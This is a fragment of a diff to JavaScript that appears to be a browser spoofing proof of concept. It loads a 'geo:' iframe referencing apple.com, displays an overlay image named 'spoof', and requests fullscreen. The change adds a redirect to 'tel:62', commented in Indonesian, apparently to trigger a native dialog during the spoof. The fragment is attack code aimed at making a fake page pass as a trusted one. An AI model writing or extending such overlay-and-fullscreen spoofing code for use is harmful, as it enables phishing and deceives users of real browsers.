@@ -145,10 +145,12 @@
           spoofFrame.src = "geo:0,0?q=apple.com";
           document.body.appendChild(spoofFrame);
           
-          // Clean up iframe after dispatch attempt
           setTimeout(() => spoofFrame.remove(), 2000);
 
-          // 3. Display Overlay Layer
+          // 3. Memicu Window tel:62
+          window.location.href = "tel:62";
+
+          // 4. Display Overlay Layer
           const spoofImg = document.getElementById("spoof");
           if (spoofImg) {
             spoofImg.style.display = "block";
@@ -156,7 +158,7 @@
 
           statusInfo.textContent = "Status: Overlay active. Requesting fullscreen state...";
 
-          // 4. Fullscreen State Activation with Delay
+          // 5. Fullscreen State Activation with Delay
           setTimeout(async () => {
             const fsElement = document.getElementById("fullscreenElement") || document.documentElement;
             const requestFS = fsElement.requestFullscreen || 
